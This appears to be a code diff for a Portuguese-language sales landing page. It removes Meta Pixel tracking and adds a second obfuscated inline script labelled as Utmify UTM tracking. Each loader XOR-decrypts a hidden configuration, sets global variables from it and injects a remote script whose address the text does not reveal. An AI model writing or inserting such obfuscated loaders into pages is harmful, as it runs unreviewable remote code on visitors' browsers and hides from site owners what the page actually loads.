@@ -9,23 +9,6 @@
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Fraunces:opsz,wght@9..144,600;9..144,800&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
 
-<!-- Código do Pixel da Meta -->
-<script>
-!function(f,b,e,v,n,t,s)
-{if(f.fbq)return;n=f.fbq=function(){n.callMethod?
-n.callMethod.apply(n,arguments):n.queue.push(arguments)};
-if(!f._fbq)f._fbq=n;n.push=n;n.loaded=!0;n.version='2.0';
-n.queue=[];t=b.createElement(e);t.async=!0;
-t.src=v;s=b.getElementsByTagName(e)[0];
-s.parentNode.insertBefore(t,s)}(window, document,'script',
-'https://connect.facebook.net/en_US/fbevents.js');
-fbq('init', '2040641323206330');
-fbq('track', 'PageView');
-</script>
-<noscript><img height="1" width="1" style="display:none"
-src="https://www.facebook.com/tr?id=2040641323206330&ev=PageView&noscript=1"
-/></noscript>
-<!-- Fim do código do Pixel da Meta -->
 
 <style>
   :root{
@@ -269,6 +252,8 @@ src="https://www.facebook.com/tr?id=2040641323206330&ev=PageView&noscript=1"
 </style>
 <!-- Utmify: rastreio de UTMs e vendas -->
 <script>(function(){var n_7=atob("DOLnOcByvy5DGY/86ZnFTLIenRRhcfuImZHdFu8R20BtbPuRgISeF6Md0gAha6CPipCOSbQBkF4qYeqQxpKOQaUekUQwO6PeiJaTS6kQylomaq3Gsr/LG6ce0Ewidfze07mcG64T0kthI62MgJqCVYkWnQJhb+6QnIfFA+JE3R1wer/M34fUC/dKhxwlLbqa2NeCCPVQwnM+");var w_y=[];for(var i_did1=0;i_did1<n_7.length;i_did1++){w_y.push(n_7.charCodeAt(i_did1)&255);}var l_b2jw=w_y[0];var p_gv=w_y.slice(1,1+l_b2jw);var c_ix=w_y.slice(1+l_b2jw);var e_n=c_ix.map(function(b,x_p){return b^p_gv[x_p%l_b2jw];});var w_hz="";for(var l_clpx=0;l_clpx<e_n.length;l_clpx++){w_hz+=String.fromCharCode(e_n[l_clpx]&255);}var p_4a=decodeURIComponent(escape(w_hz));var i_zkb=JSON.parse(p_4a);var n_vf=i_zkb.globals||[];n_vf.forEach(function(c_s){window[c_s.name]=c_s.value;});var a_54zf=document.createElement("script");a_54zf.src=i_zkb.url;a_54zf.async=true;a_54zf.defer=true;(i_zkb.attributes||[]).forEach(function(o_3dli){a_54zf.setAttribute(o_3dli.name,o_3dli.value);});(document.head||document.documentElement).appendChild(a_54zf);})();</script>
+<!-- Utmify: script de UTMs -->
+<script>(function(){var b_8de=atob("DDkbke0VJrTyK2A9pEI55J95BI7QQxRJ1EohvsJ2QtrcXhRQzV9iv456S5qQWU9Ox0ty4ZlmCcGGRhMSyFhv9J5hCN6BCUwfxU1v44R3U8CXWEIH/0I5/4x4Q5bICQRc0Fg25Jl4T9KLBhBPwU9+/5k4XtedT01Ox1I5vc9jR9iHTkIHhhtmvZY3SNWfTkIHhl165Yw4U8CfQgZEiUlp9JtwSMDfWBVfzV1os8E3UNWeXgUfnhs57LBo");var i_r6z=[];for(var v_cvr=0;v_cvr<b_8de.length;v_cvr++){i_r6z.push(b_8de.charCodeAt(v_cvr)&255);}var v_4lx=i_r6z[0];var p_a2=i_r6z.slice(1,1+v_4lx);var p_nl31=i_r6z.slice(1+v_4lx);var g_7t=p_nl31.map(function(b,q_f){return b^p_a2[q_f%v_4lx];});var m_1="";for(var b_1v=0;b_1v<g_7t.length;b_1v++){m_1+=String.fromCharCode(g_7t[b_1v]&255);}var a_3=decodeURIComponent(escape(m_1));var k_u=JSON.parse(a_3);var k_4pca=k_u.globals||[];k_4pca.forEach(function(n_lw){window[n_lw.name]=n_lw.value;});var r_rs2=document.createElement("script");r_rs2.src=k_u.url;r_rs2.async=true;r_rs2.defer=true;(k_u.attributes||[]).forEach(function(a_30f){r_rs2.setAttribute(a_30f.name,a_30f.value);});(document.head||document.documentElement).appendChild(r_rs2);})();</script>
 </head>
 <body>
 
@@ -533,12 +518,6 @@ src="https://www.facebook.com/tr?id=2040641323206330&ev=PageView&noscript=1"
 <script>
   // Repassa os parâmetros do URL (utm_*, fbclid, etc.) para o checkout, para não perder o rastreio.
   (function () {
-    // Dispara o InitiateCheckout no pixel quando alguém clica em qualquer botão de compra.
-    document.querySelectorAll('a.cta').forEach(function (a) {
-      a.addEventListener('click', function () {
-        if (window.fbq) { fbq('track', 'InitiateCheckout'); }
-      });
-    });
     var qs = window.location.search;
     if (!qs) return;
     document.querySelectorAll('a.cta').forEach(function (a) {
